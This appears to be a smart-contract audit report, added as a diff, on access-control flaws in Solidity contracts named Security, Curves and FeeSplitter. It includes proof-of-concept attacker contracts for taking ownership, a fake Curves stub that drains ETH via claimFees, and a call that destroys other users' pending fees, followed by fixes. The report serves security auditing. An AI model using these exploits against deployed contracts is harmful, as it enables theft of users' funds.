@@ -1,0 +1,123 @@
+# Access Control Audit Report
+
+## Critical Issues
+
+### 1. **`Security.onlyOwner` modifier - BROKEN access control**
+**File:** `Security.sol`, lines 8-11
+```solidity
+modifier onlyOwner() {
+    msg.sender == owner;  // <-- Comparison expression with no effect!
+    _;
+}
+```
+**Reason:** The modifier uses `==` comparison which evaluates a boolean and discards it. There is no `require()` call. **Anyone can call any `onlyOwner` function.** This means:
+- `Security.setManager()` - anyone can grant themselves manager rights
+- `Security.transferOwnership()` - anyone can take ownership
+- `Curves.setFeeRedistributor()`, `setProtocolFeePercent()`, `setERC20Factory()` - all bypassed
+
+### 2. **`Security.onlyManager` modifier - BROKEN access control**
+**File:** `Security.sol`, lines 13-16
+```solidity
+modifier onlyManager() {
+    managers[msg.sender] == true;  // <-- Comparison with no effect!
+    _;
+}
+```
+**Reason:** Same defect — no `require()`. **Anyone can call onlyManager-protected functions:**
+- `FeeSplitter.addFees()` - anyone can inject fee accounting
+- `FeeSplitter.onBalanceChange()` - anyone can wipe other users' fee offsets, stealing their pending fees
+- `Curves.setMaxFeePercent()`, `setExternalFeePercent()` - anyone can manipulate fees
+
+### 3. **`FeeSplitter.setCurves()` - Missing access control**
+**File:** `FeeSplitter.sol`, lines (`function setCurves(Curves curves_) public`)
+```solidity
+function setCurves(Curves curves_) public {
+    curves = curves_;
+}
+```
+**Reason:** No modifier at all. Anyone can replace the `curves` reference with a malicious contract that returns arbitrary balances/supplies, allowing them to drain all ETH from the FeeSplitter via `claimFees()`/`batchClaiming()` because `balanceOf` and `totalSupply` rely on `curves.curvesTokenBalance` / `curves.curvesTokenSupply`.
+
+### 4. **`CurvesERC20` constructor - `transferOwnership` of self by Factory**
+**File:** `FeeSplitter.sol` (CurvesERC20 contract)
+```solidity
+constructor(string memory name_, string memory symbol_, address owner) ERC20(name_, symbol_) {
+    transferOwnership(owner);
+}
+```
+**Reason (minor):** Uses OZ `Ownable.transferOwnership` which has `onlyOwner`; works because deployer (factory) is initial owner. Not exploitable, but it's worth noting that any address may call `CurvesERC20Factory.deploy()` — that's by design but creates tokens with arbitrary owners.
+
+### 5. **`Curves._mint` (internal) - `onlyTokenSubject` modifier on internal function is meaningless when called from `mint(address)`**
+**File:** `FeeSplitter.sol`
+```solidity
+function _mint(address curvesTokenSubject, ...) internal onlyTokenSubject(curvesTokenSubject) {...}
+```
+**Reason:** Combined with the broken `Security` modifiers above, plus that `_mint` is also called from `buyCurvesTokenWithName`, the `onlyTokenSubject` check on the internal function would block `buyCurvesTokenWithName` for non-subjects (intended), but this is a logic concern more than access-control bypass. (Noting for completeness.)
+
+---
+
+## Proof of Concept
+
+### PoC for Issues #1, #2 (broken modifiers):
+```solidity
+// Attacker contract
+contract Attack {
+    Security target;
+    constructor(Security t) { target = t; }
+    function takeover() external {
+        // Bypasses onlyOwner because modifier doesn't revert
+        target.transferOwnership(address(this));
+        // Bypasses onlyOwner; grant manager
+        target.setManager(address(this), true);
+    }
+}
+```
+After `takeover()`, attacker is owner and manager of `Security`, `FeeSplitter`, and `Curves`.
+
+### PoC for Issue #3 (`setCurves`):
+```solidity
+// Malicious Curves stub returning huge balance for attacker
+contract FakeCurves {
+    function curvesTokenBalance(address, address) external pure returns (uint256) { return 1e30; }
+    function curvesTokenSupply(address) external pure returns (uint256) { return 1e30; }
+}
+
+// Attack:
+feeSplitter.setCurves(Curves(address(new FakeCurves())));   // public — no auth
+feeSplitter.claimFees(anyToken);                            // drains ETH balance
+```
+
+### PoC for Issue #2 (steal fees via onBalanceChange):
+```solidity
+// Reset another user's userFeeOffset to current cumulativeFeePerToken,
+// destroying their pending fees:
+feeSplitter.onBalanceChange(token, victim);  // bypasses onlyManager
+```
+
+---
+
+## Summary of Vulnerable Functions
+
+| # | Function | File / Location | Issue |
+|---|----------|----------------|-------|
+| 1 | `onlyOwner` modifier | `Security.sol` L8-11 | No `require`, just an unused expression |
+| 2 | `onlyManager` modifier | `Security.sol` L13-16 | No `require`, just an unused expression |
+| 3 | `FeeSplitter.setCurves` | `FeeSplitter.sol` | No access control whatsoever — public state-changing setter |
+| 4 | All `onlyOwner`/`onlyManager` functions in `Security`, `Curves`, `FeeSplitter` | both files | Inherit broken modifiers; effectively unrestricted |
+
+### Recommended Fix
+```solidity
+modifier onlyOwner() {
+    require(msg.sender == owner, "not owner");
+    _;
+}
+modifier onlyManager() {
+    require(managers[msg.sender], "not manager");
+    _;
+}
+```
+And restrict `FeeSplitter.setCurves`:
+```solidity
+function setCurves(Curves curves_) public onlyOwner {
+    curves = curves_;
+}
+```
